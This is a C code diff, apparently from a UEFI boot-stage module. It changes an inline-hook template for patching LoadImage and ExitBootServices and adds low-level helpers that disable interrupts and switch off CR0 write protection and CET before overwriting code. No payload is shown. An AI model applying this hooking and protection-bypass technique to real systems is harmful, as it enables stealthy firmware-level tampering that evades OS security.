@@ -32,9 +32,9 @@ static EFI_LOAD_IMAGE gOriginalLoadImage = NULL;
 typedef EFI_STATUS (EFIAPI *EFI_EXIT_BOOT_SERVICES)(EFI_HANDLE ImageHandle, UINTN MapKey);
 static EFI_EXIT_BOOT_SERVICES gOriginalExitBootServices = NULL;
 
-// 12-byte inline hook: mov rax, imm64; push rax; ret
+// 12-byte inline hook: mov rax, imm64; jmp rax
 static const UINT8 gHookTemplate[12] = {
-  0x48, 0xB8, 0,0,0,0,0,0,0,0, 0x50, 0xC3
+  0x48, 0xB8, 0,0,0,0,0,0,0,0, 0xFF, 0xE0
 };
 
 static void* memcpy(void* dst, const void* src, UINTN n) {
@@ -46,11 +46,6 @@ static int memcmp(const void* a, const void* b, UINTN n) {
   const UINT8* x = (const UINT8*)a; const UINT8* y = (const UINT8*)b;
   while (n--) { if (*x != *y) return (int)*x - (int)*y; x++; y++; }
   return 0;
-}
-static void* memset(void* dst, int c, UINTN n) {
-  UINT8* d = (UINT8*)dst;
-  while (n--) *d++ = (UINT8)c;
-  return dst;
 }
 static UINTN StrLen(const CHAR16* s) { UINTN n = 0; while (s[n]) n++; return n; }
 static CHAR16 ToLower(CHAR16 c) { return (c >= L'A' && c <= L'Z') ? (CHAR16)(c + 32) : c; }
@@ -281,12 +276,50 @@ static UINT64 ReadCr0(void) {
 static void WriteCr0(UINT64 v) {
   __asm__ __volatile__("mov %0, %%cr0" :: "r"(v) : "memory");
 }
+static UINT64 ReadCr4(void) {
+  UINT64 v;
+  __asm__ __volatile__("mov %%cr4, %0" : "=r"(v));
+  return v;
+}
+static void WriteCr4(UINT64 v) {
+  __asm__ __volatile__("mov %0, %%cr4" :: "r"(v) : "memory");
+}
+static UINT64 ReadRflags(void) {
+  UINT64 v;
+  __asm__ __volatile__("pushfq; popq %0" : "=r"(v));
+  return v;
+}
+static void WriteRflags(UINT64 v) {
+  __asm__ __volatile__("pushq %0; popfq" :: "r"(v) : "memory", "cc");
+}
+static void DisableInterrupts(void) {
+  __asm__ __volatile__("cli" ::: "memory");
+}
+static void SerializeCpu(void) {
+  UINT32 eax = 0, ebx = 0, ecx = 0, edx = 0;
+  __asm__ __volatile__("cpuid" : "+a"(eax), "=b"(ebx), "=c"(ecx), "=d"(edx) :: "memory");
+}
 static void WriteWp(void* dst, const void* src, UINTN size) {
+  UINT64 rflags = ReadRflags();
+  DisableInterrupts();
   UINT64 cr0 = ReadCr0();
   BOOLEAN wp = (cr0 & 0x10000ULL) != 0;
-  if (wp) WriteCr0(cr0 & ~0x10000ULL);
+  UINT64 cr4 = 0;
+  BOOLEAN cet = FALSE;
+  if (wp) {
+    cr4 = ReadCr4();
+    cet = (cr4 & (1ULL << 23)) != 0;
+    if (cet) WriteCr4(cr4 & ~(1ULL << 23));
+    WriteCr0(cr0 & ~0x10000ULL);
+  }
   memcpy(dst, src, size);
-  if (wp) WriteCr0(cr0);
+  if (wp) {
+    WriteCr0(cr0);
+    if (cet) WriteCr4(cr4);
+  } else {
+    SerializeCpu();
+  }
+  WriteRflags(rflags);
 }
 
 //
